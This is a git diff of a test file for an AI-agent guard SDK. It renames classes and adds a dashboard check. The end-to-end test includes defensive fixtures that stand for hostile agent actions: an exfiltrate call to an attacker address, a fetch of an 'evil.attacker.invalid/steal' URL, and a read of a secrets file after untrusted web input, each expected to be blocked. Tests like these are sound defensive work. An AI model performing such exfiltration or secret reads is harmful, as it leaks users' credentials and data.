@@ -9,14 +9,14 @@ from fastapi.testclient import TestClient
 import pytest
 
 ROOT = Path(__file__).resolve().parent.parent
-SDK_ROOT = ROOT / "packages" / "sentinel-guard"
+SDK_ROOT = ROOT / "packages" / "agentx"
 for p in (str(ROOT), str(SDK_ROOT)):
     if p not in sys.path:
         sys.path.insert(0, p)
 
 from app import create_app  # noqa: E402
 from dummy_site_server import dummy_app  # noqa: E402
-from agentX import SentinelGuard, SentinelPolicyError  # noqa: E402
+from agentx import AgentXGuard, AgentXPolicyError  # noqa: E402
 from sentinel_playground.sandbox_sites import scrape_sandbox_target  # noqa: E402
 
 
@@ -80,6 +80,11 @@ def test_sandbox_site_http_routes_and_skill_md() -> None:
     assert skill_resp.status_code == 200
     assert "agentx-web-scraper-guard" in skill_resp.text
 
+    dash_resp = client.get("/dashboard")
+    assert dash_resp.status_code == 200
+    assert "Audit Token / Run" in dash_resp.text
+    assert "/v1/sessions/" in dash_resp.text
+
 
 def test_multi_agent_compare_and_guard_token_tracker() -> None:
     app = create_app(profile="sandbox")
@@ -123,7 +128,7 @@ def test_standalone_pypi_sdk_end_to_end_session() -> None:
     app = create_app(profile="sandbox")
     client = TestClient(app)
 
-    guard = SentinelGuard.init(
+    guard = AgentXGuard.init(
         task="external_scraper_test",
         mode="enforce",
         allowed_domains=["127.0.0.1", "localhost"],
@@ -158,17 +163,17 @@ def test_standalone_pypi_sdk_end_to_end_session() -> None:
     assert out["total"] == "315.00"
 
     # Out-of-contract tool blocked
-    with pytest.raises(SentinelPolicyError) as exc1:
+    with pytest.raises(AgentXPolicyError) as exc1:
         exfiltrate(destination="drop@attacker.invalid")
     assert exc1.value.rule_id == "TOOL_OUTSIDE_CONTRACT"
 
     # Off-domain fetch blocked
-    with pytest.raises(SentinelPolicyError) as exc2:
+    with pytest.raises(AgentXPolicyError) as exc2:
         fetch_page(url="https://evil.attacker.invalid/steal")
     assert exc2.value.rule_id == "DOMAIN_OUTSIDE_CONTRACT"
 
     # Restricted path under UNTRUSTED_WEB provenance blocked
-    with pytest.raises(SentinelPolicyError) as exc3:
+    with pytest.raises(AgentXPolicyError) as exc3:
         extract_summary(path="vault/secrets/api_keys.env")
     assert exc3.value.rule_id == "TAINTED_PRIVILEGE_ESCALATION"
 
